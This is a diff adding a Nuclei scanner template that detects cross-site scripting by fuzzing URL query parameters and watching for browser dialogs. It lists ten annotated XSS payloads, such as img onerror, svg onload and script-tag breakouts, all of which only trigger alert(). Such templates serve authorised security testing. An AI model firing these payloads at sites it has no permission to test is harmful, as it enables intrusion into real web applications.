@@ -1,0 +1,55 @@
+id: k11h-xss-headless
+info:
+  name: K11H XSS Detection - Headless Dialog
+  author: k11h
+  severity: high
+  description: Detects XSS vulnerabilities using headless browser dialog detection
+  reference:
+    - https://projectdiscovery.io/blog/simplifying-xss-detection-with-nuclei
+  tags: xss,headless
+
+variables:
+  xss_dialog_timeout: "2s"  # Default value, can be adjusted
+
+headless:
+  - steps:
+      - action: navigate
+        args:
+          url: "{{BaseURL}}"
+
+      - action: waitdialog
+        name: xss_detected
+        args:
+          max-duration: "{{xss_dialog_timeout}}"
+
+    stop-at-first-match: true
+
+    payloads:
+      xss:
+        - "\"><img src onerror=alert(1)>"               # Attribute breakout + event handler
+        - "\"autofocus onfocus=alert(2)//"              # Attribute injection + comment bypass
+        - "</script><script>alert(3)</script>"          # Script context breakout
+        - "'-alert(4)-'"                                # Expression context (template literals)
+        - "\\'-alert(5)//"                              # Escaped quote bypass
+        - "javascript:alert(6)"                         # Protocol handler (href, src)
+        - "\"'--!><svg onload=alert(7)>"                # Polyglot: quote+comment+tag
+        - "'><img src=x onerror=alert(8)>"              # Single quote breakout
+        - "<svg/onload=alert(9)>"                       # Compact SVG
+        - "<img src=x onerror=alert(10)>"               # Simple img (HTML context)
+
+    fuzzing:
+      - part: query
+        mode: multiple
+        fuzz:
+          - "{{xss}}"
+
+    matchers:
+      - type: dsl
+        dsl:
+          - "xss_detected == true"
+
+    extractors:
+      - type: dsl
+        dsl:
+          - 'host'
+        name: request_url
